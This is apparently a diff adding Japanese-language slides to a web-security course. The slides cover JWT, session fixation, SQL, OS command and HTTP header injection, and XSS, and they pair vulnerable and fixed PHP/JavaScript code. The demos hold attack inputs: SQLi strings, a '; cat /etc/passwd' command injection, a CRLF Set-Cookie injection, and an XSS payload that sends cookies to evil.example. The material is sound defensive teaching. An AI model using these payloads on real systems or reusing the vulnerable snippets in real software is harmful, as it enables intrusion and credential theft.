+      <div class="jwt"><span class="h">eyJhbGciOiJIUzI1NiJ9</span>.<span class="p">eyJzdWIiOiJ1MTIzIiwiZXhwIjoxNzk…</span>.<span class="s">Xk2c9…</span></div>
+      <p class="small"><span style="color:#ff7ab8">ヘッダ（アルゴリズム）</span>．<span style="color:#b48cff">ペイロード（ユーザID・有効期限）</span>．<span style="color:#3cc7e8">署名</span> ― ペイロードはBase64でエンコードしているだけで、<b>暗号化はされていない</b>。</p>
+    </div>
+    <div class="one" style="margin-top:0">サーバはトークンの署名を検証するだけで、セッションの状態を持たない。<br>→ <b>盗まれたJWTは、有効期限が切れるまで誰でも使える</b>。サーバ側から「このトークンだけ無効にする」ことが難しい。</div>
+  </div>
+  <div class="seq" data-diagram="jwt"></div>
+</section>
+
+<section class="slide" id="s-jwt2" data-title="7-4 JWTの対策（補足）">
+  <div class="eyebrow">CHAPTER 7 ― 4</div>
+  <h2>JWTを使うなら押さえたい対策 <span class="b-ext">💡 補足</span></h2>
+  <p class="small">書籍には具体的な対策の記載がないため、一般的なベストプラクティスをまとめました。</p>
+  <div class="cols">
+    <div class="why">
+      <div><b class="m">① 有効期限を短くする＋リフレッシュトークン</b><span class="r">アクセストークンは5〜15分程度にする。盗まれても悪用できる時間が短い。リフレッシュトークンは使うたびに新しいものに入れ替え（ローテーション）、古いものが再利用されたら不正と判断できる。</span></div>
+      <div><b class="m">② JavaScriptから読めない場所に保存する</b><span class="r">localStorage はXSSで読み放題。HttpOnly＋Secure＋SameSite のCookieに保存すれば、第7章-1と同じ理由で持ち出せない（CSRF対策は別途必要）。</span></div>
+      <div><b class="m">③ 失効の仕組みを用意する</b><span class="r">トークンID（<code>jti</code>）の失効リストや、ユーザごとのトークン世代番号をサーバに持つ。ログアウトやパスワード変更時に、発行済みのトークンを無効にできる。</span></div>
+    </div>
+    <div class="why">
+      <div><b class="m">④ 検証を厳格にする</b><span class="r">受け付けるアルゴリズムをサーバ側で固定し、<code>alg: none</code> などを拒否する。<code>exp</code>・<code>iss</code>・<code>aud</code> も必ず検証する。署名を検証しないと、改ざんしたトークンが通る。</span></div>
+      <div><b class="m">⑤ ペイロードに秘密情報を入れない</b><span class="r">Base64をデコードすれば誰でも読めるため。</span></div>
+      <table class="t small">
+        <tr><th></th><th>サーバ側セッション</th><th>JWT（状態なし）</th></tr>
+        <tr><td>盗まれたときの即時失効</td><td class="def">簡単（サーバで削除）</td><td class="warn">工夫が必要</td></tr>
+        <tr><td>サーバの状態管理</td><td>必要</td><td>不要（スケールしやすい）</td></tr>
+      </table>
+    </div>
+  </div>
+  <div class="level">
+    <div class="lv-root"><h4>✅ 根本的対策</h4><ul><li>XSSを作らない（盗まれる経路を断つ）</li><li>署名とクレームを厳格に検証する</li></ul></div>
+    <div class="lv-mit"><h4>🛟 被害軽減策</h4><ul><li>短い有効期限とリフレッシュトークンのローテーション</li><li>HttpOnly Cookie に保存する／失効リスト</li></ul></div>
+    <div class="lv-no"><h4>⚠ これだけでは不十分</h4><ul><li>「署名があるから安全」― 署名は改ざんを防ぐだけで、<b>盗用は防がない</b></li></ul></div>
+  </div>
+</section>
+
+<!-- ============================================================
+     第8章 認証情報の突破
+     ============================================================ -->
+<section class="slide chapter" id="s-ch8" data-title="第8章 認証情報の突破" data-chapter="1">
+  <div class="num">08</div>
+  <div class="eyebrow">CHAPTER 8</div>
+  <h1>認証情報の突破</h1>
+  <p class="lead">セッションIDを「盗む」「推測する」「使わせる」攻撃と、その対策をまとめて整理します。</p>
+  <div class="cols3">
+    <div class="card"><h3>👂 盗む</h3>通信の盗聴、XSSによる窃取</div>
+    <div class="card"><h3>🎲 推測する</h3>連番や時刻ベースの、予測しやすいセッションID</div>
+    <div class="card"><h3>📌 使わせる</h3>攻撃者が用意したIDで被害者にログインさせる＝<b>セッションフィクセーション</b></div>
+  </div>
+</section>
+
+<section class="slide" id="s-pillars" data-title="8-1 セッションハイジャック対策の4本柱">
+  <div class="eyebrow">CHAPTER 8 ― 1</div>
+  <h2>セッションハイジャック対策の4本柱 <span class="b-book">📘 書籍</span></h2>
+  <p>列見出しの対策をクリックすると、その対策が<b>どの脅威を塞ぐか</b>が強調表示されます。</p>
+  <table class="t" id="pillarTable">
+    <tr><th>脅威 ＼ 対策</th>
+      <th class="c" data-col="1" style="cursor:pointer">① 通信経路の暗号化<br><small>HTTPS</small></th>
+      <th class="c" data-col="2" style="cursor:pointer">② Cookieの安全設定<br><small>Secure</small></th>
+      <th class="c" data-col="3" style="cursor:pointer">② Cookieの安全設定<br><small>HttpOnly</small></th>
+      <th class="c" data-col="4" style="cursor:pointer">③ 予測困難な<br>セッションID</th>
+      <th class="c" data-col="5" style="cursor:pointer">④ 短めの<br>有効期限</th></tr>
+    <tr><td>通信の盗聴（公衆Wi-Fiなど）</td><td class="c">◎</td><td class="c">◎</td><td></td><td></td><td class="c">△</td></tr>
+    <tr><td>XSSによるCookieの窃取</td><td></td><td></td><td class="c">◎</td><td></td><td class="c">△</td></tr>
+    <tr><td>IDの推測・総当たり</td><td></td><td></td><td></td><td class="c">◎</td><td class="c">△</td></tr>
+    <tr><td>盗まれたIDの長期間の悪用</td><td></td><td></td><td></td><td></td><td class="c">◎</td></tr>
+  </table>
+  <div class="card" id="pillarExplain" style="min-height:92px">
+    <span class="small">◎＝その経路を塞ぐ ／ △＝被害を小さくする。対策の列見出しをクリックしてください。</span>
+  </div>
+  <p class="small">ポイント：<b>1つの対策ですべての脅威を防げるものはない</b>。4つをセットで実施して初めて「セッション管理の基本はできている」と言えます。</p>
+</section>
+
+<section class="slide" id="s-pillars2" data-title="8-1 予測困難なIDと有効期限">
+  <div class="eyebrow">CHAPTER 8 ― 1</div>
+  <h2>予測困難なセッションID と 有効期限</h2>
+  <div class="cols">
+    <div>
+      <div class="demo" id="demoSid">
+        <div class="title">🎲 デモ：推測できるID と できないID</div>
+        <button data-act="seq">連番IDを発行</button> <button data-act="rnd">乱数IDを発行</button>
+        <div class="lbl">連番：自分のIDが分かれば、前後の番号を試すだけで他人のIDに当たる</div>
+        <div class="out" data-out="seq">（ボタンを押してください）</div>
+        <div class="lbl">暗号論的乱数（128bit）：総当たりには 2<sup>128</sup> ≒ 3.4×10<sup>38</sup> 通りの試行が必要</div>
+        <div class="out" data-out="rnd">（ボタンを押してください）</div>
+      </div>
+      <p class="small">自作せず、<b>フレームワーク標準のセッション機構</b>を使うのが基本です。標準の機構は暗号論的に安全な乱数でIDを作っています。<span class="b-ext">💡 補足</span></p>
+    </div>
+    <div class="why">
+      <div><b class="m">予測困難なセッションIDを使う</b><span class="r">IDの「手がかり」がなく、総当たりでは現実的な時間で当たらない。</span></div>
+      <div><b class="m">セッションの有効期限を短めにする</b><span class="r">盗まれてしまっても、<b>悪用できる時間</b>を短くできる。</span></div>
+      <div style="border-left-color:var(--warn)"><b class="m">💡 有効期限は2種類で考える</b> <span class="b-ext">補足</span>
+        <span class="small"><b>無操作タイムアウト</b>（例：30分操作がなければ失効）と、<b>絶対タイムアウト</b>（例：ログインから8時間で失効）。両方をサーバ側で判定します（Cookieの期限だけではクライアント側で延ばせるため）。ログアウト時は、サーバ側のセッションも破棄します。</span></div>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-fixation" data-title="8-2 セッションフィクセーション">
+  <div class="eyebrow">CHAPTER 8 ― 2</div>
+  <h2>セッションフィクセーション（セッション固定化攻撃）<span class="b-book">📘 書籍</span></h2>
+  <div class="one">IDを盗むのではなく、<b>攻撃者が知っているIDを被害者に使わせて</b>ログインさせる。ログインしてもIDが変わらないと、攻撃者のIDが「被害者としてログイン済み」になる。</div>
+  <div class="seq" data-diagram="fixation"></div>
+</section>
+
+<section class="slide" id="s-fixation2" data-title="8-2 フィクセーションの対策">
+  <div class="eyebrow">CHAPTER 8 ― 2</div>
+  <h2>対策：ログイン成功直後にセッションIDを再発行 <span class="b-book">📘 書籍</span></h2>
+  <div class="cols">
+    <div>
+      <div class="codelabel bad">✗ ログイン後も同じIDを使い続ける</div>
+      <pre class="bad">if (password_verify($pass, $user['hash'])) {
+    $_SESSION['user_id'] = $user['id'];   <span class="cm">// IDはそのまま</span>
+}</pre>
+      <div class="codelabel good">✓ 認証に成功したら、新しいIDを発行して古いIDを破棄する</div>
+      <pre class="good">if (password_verify($pass, $user['hash'])) {
+    <span class="hl-g">session_regenerate_id(true);</span>   <span class="cm">// true = 古いセッションを削除</span>
+    $_SESSION['user_id'] = $user['id'];
+}</pre>
+      <pre class="small"><span class="cm">; php.ini（💡補足：外部から渡されたIDを受け付けにくくする）</span>
+session.use_strict_mode = 1   <span class="cm">; サーバが発行していないIDを拒否する</span>
+session.use_only_cookies = 1  <span class="cm">; URLのIDを使わない</span></pre>
+    </div>
+    <div class="why">
+      <div><b class="m">ログイン直後にIDを再発行し、古いIDを破棄する</b><span class="r">攻撃者が知っているのは<b>ログイン前のID</b>だけ。ログインした瞬間にIDが入れ替わるので、攻撃者のIDは「未ログインの、もう存在しないセッション」になり、何の権限も持たない。</span></div>
+      <div style="border-left-color:var(--warn)"><b class="m">💡 再発行すべきタイミング</b> <span class="b-ext">補足</span><span class="small">ログイン時だけでなく、<b>権限が変わるとき</b>（管理者モードへの切り替え、追加認証の成功など）にも再発行します。</span></div>
+    </div>
+  </div>
+  <div class="level">
+    <div class="lv-root"><h4>✅ 根本的対策</h4><ul><li>認証の成功直後にIDを再発行し、古いIDを破棄する</li></ul></div>
+    <div class="lv-mit"><h4>🛟 被害軽減策</h4><ul><li>URLのセッションIDを受け付けない</li><li>未発行のIDを拒否する（strict mode）</li></ul></div>
+    <div class="lv-no"><h4>⚠ これだけでは不十分</h4><ul><li>再発行しても<b>古いIDを残す</b>（<code>session_regenerate_id()</code> を引数なしで呼ぶ）と、古いIDも使えてしまう</li></ul></div>
+  </div>
+</section>
+
+<!-- ============================================================
+     第9章 インジェクション攻撃
+     ============================================================ -->
+<section class="slide chapter" id="s-ch9" data-title="第9章 インジェクション攻撃" data-chapter="1">
+  <div class="num">09</div>
+  <div class="eyebrow">CHAPTER 9</div>
+  <h1>インジェクション攻撃</h1>
+  <p class="lead">すべてのインジェクションに共通する本質は、<b>「データ」のつもりで渡した文字列が「命令（コード）」として解釈される</b>ことです。</p>
+  <div class="essence">
+    <div class="small" style="font-family:inherit">開発者が想定した構造：</div>
+    SELECT * FROM users WHERE id = '<span class="tok-data">ここは値（データ）</span>'
+    <div class="small" style="font-family:inherit;margin-top:10px">攻撃者の入力によって、値の枠を「はみ出した」状態：</div>
+    SELECT * FROM users WHERE id = '<span class="tok-data"></span>'<span class="tok-code"> OR '1'='1' --</span>'
+  </div>
+  <table class="t" style="max-width:900px">
+    <tr><th>種類</th><th>解釈するもの</th><th>はみ出すための記号</th></tr>
+    <tr><td>SQLインジェクション</td><td>データベース</td><td><code>'</code> <code>;</code> <code>--</code></td></tr>
+    <tr><td>OSコマンドインジェクション</td><td>シェル</td><td><code>;</code> <code>|</code> <code>&amp;&amp;</code> <code>$( )</code> <code>`</code></td></tr>
+    <tr><td>HTTPヘッダインジェクション</td><td>ブラウザ・プロキシ</td><td>改行コード（CR <code>%0D</code> / LF <code>%0A</code>）</td></tr>
+    <tr><td>XSS（第10章）</td><td>ブラウザ（HTML/JS）</td><td><code>&lt;</code> <code>&gt;</code> <code>"</code> <code>'</code></td></tr>
+  </table>
+</section>
+
+<section class="slide" id="s-sqli" data-title="9-1 SQLインジェクション">
+  <div class="eyebrow">CHAPTER 9 ― 1</div>
+  <h2>SQLインジェクション <span class="b-book">📘 書籍</span></h2>
+  <div class="one">入力値を文字列連結でSQL文に埋め込むと、入力に含まれる <code>'</code> などでSQL文の<b>構造そのもの</b>を書き換えられる。情報漏えい・改ざん・削除・認証の突破につながる。</div>
+  <div class="seq" data-diagram="sqli"></div>
+</section>
+
+<section class="slide" id="s-sqli-demo" data-title="9-1 SQLiデモ">
+  <div class="eyebrow">CHAPTER 9 ― 1</div>
+  <h2>デモ：入力値がSQL文の中でどう解釈されるか</h2>
+  <div class="demo" id="demoSql">
+    <div class="title">ログインフォームの「ユーザID」欄（パスワードの照合も同じSQL文で行う想定）</div>
+    <input type="text" value="' OR '1'='1' --" aria-label="ユーザID">
+    <div class="presets"><span>例：</span>
+      <button data-v="alice">alice（通常）</button>
+      <button data-v="' OR '1'='1' --">' OR '1'='1' --</button>
+      <button data-v="admin' --">admin' --</button>
+      <button data-v="O'Reilly">O'Reilly（正当な ' を含む名前）</button>
+    </div>
+    <div class="cols3">
+      <div><div class="lbl atk">✗ 文字列連結</div><div class="out" data-out="concat"></div><div class="verdict" data-v="concat"></div></div>
+      <div><div class="lbl warn">△ エスケープ処理</div><div class="out" data-out="escape"></div><div class="verdict" data-v="escape"></div></div>
+      <div><div class="lbl def">◎ 静的プレースホルダ</div><div class="out" data-out="bind"></div><div class="verdict" data-v="bind"></div></div>
+    </div>
+    <p class="small"><span class="tok-data">緑</span>＝値（データ）として扱われる部分、<span class="tok-code">赤</span>＝SQLの構文として解釈される部分、<span class="tok-dead">取り消し線</span>＝コメントとして無視される部分</p>
+  </div>
+</section>
+
+<section class="slide" id="s-sqli2" data-title="9-1 SQLiの対策">
+  <div class="eyebrow">CHAPTER 9 ― 1</div>
+  <h2>SQLインジェクションの対策と「なぜ守れるか」</h2>
+  <div class="cols">
+    <div>
+      <div class="codelabel bad">✗ 文字列連結</div>
+      <pre class="bad">$sql = "SELECT * FROM users WHERE id = '" . <span class="hl-a">$_POST['id']</span> . "'";
+$pdo-&gt;query($sql);</pre>
+      <div class="codelabel good">✓ 静的プレースホルダ（PDO）</div>
+      <pre class="good">$pdo = new PDO($dsn, $u, $p, [
+    <span class="hl-g">PDO::ATTR_EMULATE_PREPARES =&gt; false</span>,  <span class="cm">// 💡 DB側で準備する</span>
+    PDO::ATTR_ERRMODE =&gt; PDO::ERRMODE_EXCEPTION,
+]);
+$st = $pdo-&gt;prepare('SELECT * FROM users WHERE id = <span class="hl-g">?</span>');
+$st-&gt;execute([$_POST['id']]);</pre>
+      <p class="small"><span class="b-ext">💡 補足</span> PDO（MySQL）は既定でプレースホルダを<b>ライブラリ側で組み立てる</b>（動的プレースホルダ／エミュレーション）設定になっています。<code>ATTR_EMULATE_PREPARES =&gt; false</code> にすると、DB側で処理する静的プレースホルダになります。</p>
+    </div>
+    <div class="why">
+      <div><b class="m">静的プレースホルダ（バインド機構）<span class="b-book">📘</span></b><span class="r">SQL文の構造（<code>?</code> の位置）を<b>先にDBへ送って確定</b>させ、値は後から別に渡す。値は最初から最後まで「データ」としてしか扱われないので、どんな文字が入っていても構造は変わらない。</span></div>
+      <div style="border-left-color:var(--warn)"><b class="m">エスケープ処理 <span class="b-book">📘</span></b><span class="r"><code>'</code> を <code>''</code> などに変換し、値の枠からはみ出せないようにする。</span><span class="small warn">DBの種類・文字コード・文脈ごとに正しく行う必要があり、1か所でも漏れると突破される。数値の項目（<code>id = 1 OR 1=1</code>）のように引用符で囲まない箇所では効かない。</span></div>
+      <div style="border-left-color:var(--warn)"><b class="m">エラーメッセージの適切な処理 <span class="b-book">📘</span></b><span class="r">DBのエラー内容（テーブル名・SQL文）を画面に出さない。攻撃者が構造を探るための手がかりを与えない。</span><span class="small">本番環境では <code>display_errors=Off</code> にしてログに記録する。これは被害軽減策で、脆弱性そのものはなくならない。</span></div>
+    </div>
+  </div>
+  <div class="level">
+    <div class="lv-root"><h4>✅ 根本的対策</h4><ul><li><b>すべての</b>SQLで静的プレースホルダを使う</li><li>💡 テーブル名・列名・<code>ORDER BY</code> などプレースホルダにできない箇所は、許可リストから選ぶ</li></ul></div>
+    <div class="lv-mit"><h4>🛟 被害軽減策</h4><ul><li>詳細なエラーを表示しない</li><li>💡 DBユーザの権限を最小にする（参照専用など）</li></ul></div>
+    <div class="lv-no"><h4>⚠ これだけでは不十分</h4><ul><li>エスケープ処理<b>だけ</b>に頼る</li><li>入力チェックで <code>'</code> を弾くだけ（正当な入力「O'Reilly」も弾くうえ、他の手口が残る）</li></ul></div>
+  </div>
+</section>
+
+<section class="slide" id="s-oscmd" data-title="9-2 OSコマンドインジェクション">
+  <div class="eyebrow">CHAPTER 9 ― 2</div>
+  <h2>OSコマンドインジェクション <span class="b-book">📘 書籍</span></h2>
+  <div class="one">アプリがシェル経由でOSコマンドを実行するとき、入力に <code>;</code> や <code>|</code> を混ぜられると、<b>攻撃者が任意のコマンドを実行</b>できる。サーバの完全な乗っ取りにつながりやすい。</div>
+  <div class="seq" data-diagram="oscmd"></div>
+  <div class="cols">
+    <div>
+      <div class="codelabel bad">✗ 入力値をシェルの文字列に連結する</div>
+      <pre class="bad">$host = $_GET['host'];
+system("ping -c 1 " . <span class="hl-a">$host</span>);
+<span class="cm">// host = "example.com; cat /etc/passwd"</span>
+<span class="cm">// → ping -c 1 example.com<span class="hl-a">; cat /etc/passwd</span></span></pre>
+    </div>
+    <div>
+      <div class="codelabel good">✓ 許可パターンで検証し、シェルを経由しない</div>
+      <pre class="good">if (!preg_match('/\A[a-zA-Z0-9.-]{1,253}\z/', $host)) {
+    exit('invalid host');           <span class="cm">// 許可リスト方式</span>
+}
+<span class="cm">// 💡 配列で渡すとシェルを起動しない（PHP 7.4以降）</span>
+$p = proc_open(['ping', '-c', '1', '--', $host], $spec, $pipes);</pre>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-oscmd2" data-title="9-2 OSコマンドの対策">
+  <div class="eyebrow">CHAPTER 9 ― 2</div>
+  <h2>OSコマンドインジェクションの対策と「なぜ守れるか」</h2>
+  <div class="why">
+    <div><b class="m">① OSコマンドの呼び出しを避ける <span class="b-book">📘</span></b><span class="r">シェルがなければ、<code>;</code> や <code>|</code> を「コマンドの区切り」と解釈する主体そのものがない。ファイル操作・メール送信・画像変換などは、言語の関数やライブラリで代わりにできることが多い。</span></div>
+    <div><b class="m">② 入力値のチェック（バリデーション）<span class="b-book">📘</span></b><span class="r">ホスト名なら英数字・<code>.</code>・<code>-</code> だけ、のように<b>許可する文字だけを通す（許可リスト）</b>。シェルの特殊文字が入る余地がなくなる。「危険な記号を弾く（拒否リスト）」方式は漏れやすい。</span></div>
+    <div style="border-left-color:var(--warn)"><b class="m">③ 権限を最小限にする <span class="b-book">📘</span></b><span class="r">Webアプリを動かすOSユーザに必要最小限の権限しか与えない。突破されたときに、読める・書ける範囲を小さくする（被害軽減策）。</span></div>
+  </div>
+  <div class="level">
+    <div class="lv-root"><h4>✅ 根本的対策</h4><ul><li>シェルを経由しない（関数・ライブラリを使う／引数を配列で渡す）</li><li>やむを得ない場合は、許可リストで検証する ＋ 💡 <code>escapeshellarg()</code> で引数ごとにエスケープする</li></ul></div>
+    <div class="lv-mit"><h4>🛟 被害軽減策</h4><ul><li>実行ユーザの最小権限化</li><li>💡 コンテナ化して、外部への通信を制限する</li></ul></div>
+    <div class="lv-no"><h4>⚠ これだけでは不十分</h4><ul><li><code>;</code> だけを弾く（<code>|</code>、<code>&amp;&amp;</code>、<code>$( )</code>、改行など、手口は多い）</li><li>💡 シェルを使わなくても、<code>-</code> で始まる値が<b>コマンドのオプション</b>として解釈されることがある → <code>--</code> で区切る</li></ul></div>
+  </div>
+</section>
+
+<section class="slide" id="s-header" data-title="9-3 HTTPヘッダインジェクション">
+  <div class="eyebrow">CHAPTER 9 ― 3</div>
+  <h2>HTTPヘッダインジェクション <span class="b-book">📘 書籍</span></h2>
+  <div class="one">HTTPヘッダは<b>改行（CR LF）で区切られる</b>。入力値をそのままヘッダに入れると、改行を混ぜて<b>任意のヘッダ（Set-Cookieなど）や本文</b>を追加できる。</div>
+  <div class="cols">
+    <div class="demo" id="demoHdr">
+      <div class="title">リダイレクト先を <code>page</code> パラメータで受け取る処理</div>
+      <pre style="margin:0 0 8px">header("Location: /?page=" . $_GET['page']);</pre>
+      <input type="text" value="top%0D%0ASet-Cookie: SID=attacker" aria-label="pageの値">
+      <div class="presets"><span>例：</span>
+        <button data-v="top">top（通常）</button>
+        <button data-v="top%0D%0ASet-Cookie: SID=attacker">Set-Cookieを追加</button>
+        <button data-v="top%0D%0A%0D%0A&lt;script&gt;alert(1)&lt;/script&gt;">本文を追加</button>
+      </div>
+      <div class="ctrl"><span class="seg"><button data-m="atk" class="on-atk">⚔ 対策なし</button><button data-m="def">🛡 改行を削除</button></span></div>
+      <div class="lbl">サーバが返すレスポンス</div>
+      <div class="out" data-out="resp"></div>
+    </div>
+    <div>
+      <h3>何が起きるか</h3>
+      <ul class="tight">
+        <li><b>Set-Cookie の追加</b> → 攻撃者のセッションIDを被害者に固定できる（＝第8章のセッションフィクセーション）</li>
+        <li><b>空行で本文を開始</b> → 任意のHTMLやスクリプトを表示できる（＝XSS）</li>
+        <li>💡 キャッシュサーバに偽のレスポンスを保存させる（キャッシュ汚染）</li>
+      </ul>
+      <div class="why" style="margin-top:12px">
+        <div><b class="m">改行コードを削除する <span class="b-book">📘</span></b><span class="r">ヘッダを区切る唯一の記号が改行なので、それがなければ値は<b>1つのヘッダの中</b>にとどまる。</span></div>
+        <div><b class="m">最新の言語・フレームワークを使う <span class="b-book">📘</span></b><span class="r">現在のPHPの <code>header()</code> や主要フレームワークは、改行を含むヘッダの出力を拒否する。古いバージョンを使い続けないことが対策になる。</span></div>
+      </div>
+      <p class="small"><span class="b-ext">💡 補足</span> 自前でソケットにヘッダを書き出す処理や、メールヘッダ（<code>mail()</code> の追加ヘッダ）でも同じ問題が起きます。</p>
+    </div>
+  </div>
+</section>
+
+<!-- ============================================================
+     第10章 クライアントサイドへの攻撃
+     ============================================================ -->
+<section class="slide chapter" id="s-ch10" data-title="第10章 クライアントサイドへの攻撃" data-chapter="1">
+  <div class="num">10</div>
+  <div class="eyebrow">CHAPTER 10</div>
+  <h1>クライアントサイドへの攻撃</h1>
+  <p class="lead">ブラウザは「正規サイトから来たもの」を信頼して実行します。<br>その信頼を悪用し、<b>被害者のブラウザに攻撃者の意図した動作をさせる</b>攻撃です。</p>
+  <div class="cols3">
+    <div class="card"><h3>XSS</h3>正規サイトのページに<b>攻撃者のスクリプト</b>を混ぜて実行させる</div>
+    <div class="card"><h3>CSRF</h3>罠サイトから、被害者のログイン状態で<b>意図しないリクエスト</b>を送らせる</div>
+    <div class="card"><h3>クリックジャッキング</h3>透明にした正規サイトを重ね、<b>意図しないクリック</b>をさせる</div>
+  </div>
+</section>
+
+<section class="slide" id="s-xss" data-title="10-1 XSSの3類型">
+  <div class="eyebrow">CHAPTER 10 ― 1</div>
+  <h2>クロスサイトスクリプティング（XSS）の3類型 <span class="b-book">📘 書籍</span></h2>
+  <div class="tabs">
+    <div class="tab-btns"><button class="on">格納型（Stored）</button><button>反射型（Reflected）</button><button>DOM型（DOM-based）</button></div>
+    <div class="tab-panel on">
+      <p>掲示板・プロフィール・商品レビューなどに保存されたスクリプトが、<b>閲覧した全員</b>のブラウザで実行される。罠のURLを踏ませる必要がなく、被害が広がりやすい。</p>
+      <div class="seq" data-diagram="xss-stored"></div>
+    </div>
+    <div class="tab-panel">
+      <p>検索語やエラーメッセージなど、<b>リクエストの値をそのまま画面に出す</b>箇所を悪用する。罠のURLを踏ませる必要がある。</p>
+      <div class="seq" data-diagram="xss-reflected"></div>
+    </div>
+    <div class="tab-panel">
+      <p><b>ブラウザ上のJavaScript</b>が、URLなどの値を危険な方法でDOMに書き込むことで起きる。サーバを経由しないこともあり、<b>サーバ側の対策やWAFでは見えない</b>場合がある。</p>
+      <div class="seq" data-diagram="xss-dom"></div>
+    </div>
+  </div>
+  <p class="small">どの型でも、実行されたスクリプトは<b>正規サイトの権限</b>で動きます：Cookieの窃取、画面の書き換え（偽のログインフォーム）、被害者としての操作、入力内容の盗み見など。</p>
+</section>
+
+<section class="slide" id="s-xss-demo" data-title="10-1 XSSデモ（エスケープ）">
+  <div class="eyebrow">CHAPTER 10 ― 1</div>
+  <h2>デモ：出力時のエスケープで何が変わるか</h2>
+  <div class="demo" id="demoXss">
+    <div class="title">掲示板の投稿本文（このデモはスクリプトを実行しません。ブラウザがどう解釈するかを表示するだけです）</div>
+    <input type="text" value="&lt;script&gt;fetch('//evil.example/?c='+document.cookie)&lt;/script&gt;" aria-label="投稿本文">
+    <div class="presets"><span>例：</span>
+      <button data-v="こんにちは！">普通の文章</button>
+      <button data-v="&lt;script&gt;fetch('//evil.example/?c='+document.cookie)&lt;/script&gt;">&lt;script&gt;</button>
+      <button data-v="&lt;img src=x onerror=&quot;alert(1)&quot;&gt;">&lt;img onerror&gt;</button>
+      <button data-v="&lt;a href=&quot;javascript:alert(1)&quot;&gt;詳細&lt;/a&gt;">javascript: URL</button>
+    </div>
+    <div class="cols">
+      <div>
+        <div class="lbl atk">✗ そのまま出力（<code>echo $body;</code> / <code>el.innerHTML = body</code>）</div>
+        <div class="out" data-out="raw"></div>
+        <div class="verdict" data-v="raw"></div>
+      </div>
+      <div>
+        <div class="lbl def">◎ エスケープして出力（<code>htmlspecialchars</code> / <code>el.textContent = body</code>）</div>
+        <div class="out" data-out="esc"></div>
+        <div class="lbl">画面上の表示</div>
+        <div class="out" data-out="view" style="font-family:inherit"></div>
+        <div class="verdict ok">記号が文字として表示されるだけで、タグやスクリプトとしては解釈されない</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-xss2" data-title="10-1 XSSの根本的対策">
+  <div class="eyebrow">CHAPTER 10 ― 1</div>
+  <h2>XSSの根本的対策：脆弱性を作らない <span class="b-book">📘 書籍</span></h2>
+  <div class="cols">
+    <div class="why">
+      <div><b class="m">① 出力時のエスケープ処理</b><span class="r"><code>&lt;</code> → <code>&amp;lt;</code> のように変換すると、ブラウザはそれを<b>タグの始まりではなく文字</b>として扱う。HTMLの構造からはみ出せない（第9章と同じ考え方）。</span></div>
+      <div><b class="m">② 安全なDOM操作の使用</b><span class="r"><code>textContent</code> や <code>setAttribute</code> は値を常に文字列として扱い、HTMLとして解析しない。<code>innerHTML</code>・<code>document.write</code>・<code>outerHTML</code> に外部の値を渡さない。</span></div>
+      <div><b class="m">③ リンク先URLの確認</b><span class="r"><code>href</code> に <code>javascript:</code> で始まるURLを入れられると、エスケープしていてもクリックでスクリプトが動く。<code>http:</code> / <code>https:</code> で始まるものだけを許可する。</span></div>
+    </div>
+    <div>
+      <div class="codelabel bad">✗ 脆弱な例</div>
+      <pre class="bad">&lt;p&gt;&lt;?= <span class="hl-a">$comment</span> ?&gt;&lt;/p&gt;
+&lt;input value=&lt;?= <span class="hl-a">h($name)</span> ?&gt;&gt;  <span class="cm">// 引用符がない</span>
+el.<span class="hl-a">innerHTML</span> = location.hash.slice(1);
+&lt;a href="&lt;?= h(<span class="hl-a">$url</span>) ?&gt;"&gt;  <span class="cm">// javascript: が通る</span></pre>
+      <div class="codelabel good">✓ 安全な例</div>
+      <pre class="good">function h($s) { return htmlspecialchars($s, <span class="hl-g">ENT_QUOTES</span>, 'UTF-8'); }
+&lt;p&gt;&lt;?= h($comment) ?&gt;&lt;/p&gt;
+&lt;input value="&lt;?= h($name) ?&gt;"&gt;   <span class="cm">// 属性値は必ず "" で囲む</span>
+el.<span class="hl-g">textContent</span> = location.hash.slice(1);
+if (!preg_match('#\Ahttps?://#i', $url)) $url = '#';</pre>
+      <p class="small"><span class="b-ext">💡 補足</span> React・Vue などのフレームワークは、標準で自動的にエスケープします。危険なのは <code>dangerouslySetInnerHTML</code>・<code>v-html</code> などの<b>エスケープを解除する機能</b>を使う箇所と、<code>href</code> の値です。<code>&lt;script&gt;</code> の中・イベント属性・CSS の中は、HTMLとは別のエスケープが必要になるため、そこに値を埋め込まない設計にします。</p>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-xss3" data-title="10-1 XSSの被害軽減策">
+  <div class="eyebrow">CHAPTER 10 ― 1</div>
+  <h2>XSSの被害軽減策：漏れたときの保険 <span class="b-book">📘 書籍</span></h2>
+  <div class="cols">
+    <div>
+      <div class="layers">
+        <div class="l-root"><b>出力時のエスケープ・安全なDOM操作・URLの確認</b><span class="tag def">根本的対策＝脆弱性を作らない</span></div>
+        <div class="l-mit"><b>CSP</b>：許可したスクリプト以外を実行させない<span class="tag warn">実行を防ぐ</span></div>
+        <div class="l-mit"><b>WAF</b>：攻撃らしいリクエストを入口で遮断する<span class="tag warn">届く前に止める</span></div>
+        <div class="l-mit"><b>HttpOnly</b>：実行されてもCookieを読ませない<span class="tag warn">盗まれるものを減らす</span></div>
+      </div>
+      <p class="small">被害軽減策は、根本的対策を<b>「すり抜けたとき」</b>の保険です。保険だけを実施しても、XSSの脆弱性は残ります。</p>
+    </div>
+    <div class="why">
+      <div><b class="m">Content-Security-Policy（CSP）</b><span class="r">ブラウザに「このページで実行してよいスクリプト」を指示するヘッダ。攻撃者が埋め込んだスクリプトは許可されていないので、ブラウザが実行しない。</span>
+<pre style="font-size:13px">Content-Security-Policy: script-src 'nonce-<span class="hl-g">r4nd0m</span>' 'strict-dynamic';
+  object-src 'none'; base-uri 'none'
+&lt;script nonce="<span class="hl-g">r4nd0m</span>"&gt;…&lt;/script&gt;  <span class="cm">← 実行される</span>
+&lt;script&gt;…&lt;/script&gt;               <span class="cm">← 拒否される</span></pre>
+      <span class="small">💡 nonce はリクエストごとにランダムな値を生成します。まず <code>Content-Security-Policy-Report-Only</code> で違反の報告だけを受け取り、影響を確認してから適用すると安全です。</span></div>
+      <div><b class="m">WAF（Web Application Firewall）</b><span class="r">リクエストの中身を検査し、既知の攻撃パターンを遮断する。アプリを直すまでの「仮の対策」としても使える。</span><span class="small warn">パターンの書き方を変えればすり抜けられることがあり、DOM型（<code>#</code> 以降）はサーバに届かないので見えない。</span></div>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-csrf" data-title="10-2 CSRF">
